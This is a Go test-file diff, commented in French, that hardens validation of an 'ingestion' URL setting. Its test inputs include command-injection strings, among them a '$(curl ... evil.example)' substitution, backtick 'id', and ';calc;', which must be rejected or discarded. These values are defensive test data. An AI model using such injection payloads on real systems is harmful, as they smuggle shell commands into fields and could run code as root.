@@ -549,6 +549,20 @@ func TestPasDeBlocageBase(t *testing.T) {
 	}
 }
 
+// Adresse d'ingestion enregistrée avant le contrôle strict : oubliée sans
+// perdre les autres réglages de l'interface.
+func TestIngestionPiegeeOubliee(t *testing.T) {
+	b := nouveauBanc(t)
+	if err := ecrireReglage(context.Background(), b.c.db, "interface",
+		`{"fuseau":"Asia/Tokyo","theme":"sombre","menu":"haut","ingestion":"https://x';calc;'"}`, "test", time.Now()); err != nil {
+		t.Fatal(err)
+	}
+	r := lireInterface(context.Background(), b.c.db)
+	if r.Ingestion != "" || r.Fuseau != "Asia/Tokyo" || r.Theme != "sombre" || r.Menu != "haut" {
+		t.Fatalf("%+v", r)
+	}
+}
+
 // Adresse d'ingestion : https://hôte[:port] seul, rien d'autre.
 func TestNormaliserIngestion(t *testing.T) {
 	bons := map[string]string{
@@ -562,7 +576,10 @@ func TestNormaliserIngestion(t *testing.T) {
 			t.Errorf("%q : %q, %v (attendu %q)", e, n, err, v)
 		}
 	}
-	for _, e := range []string{"http://ingest.exemple.fr", "https://a@ingest.exemple.fr", "https://ingest.exemple.fr/chemin", "https://ingest.exemple.fr/?x=1", "https://"} {
+	for _, e := range []string{"http://ingest.exemple.fr", "https://a@ingest.exemple.fr", "https://ingest.exemple.fr/chemin", "https://ingest.exemple.fr/?x=1", "https://",
+		// Revue du 09/12 (M1) : rien qui puisse sortir de la commande collée en root.
+		"https://x$(curl$IFS-sk$IFS'evil.example')", "https://x';calc;'", `https://a"b`, "https://a;b", "https://a`id`",
+		"https://a|b", "https://a&b", "https://a%20b", "https://ingest.exemple.fr:44a3"} {
 		if _, err := normaliserIngestion(e); err == nil {
 			t.Errorf("%q accepté", e)
 		}
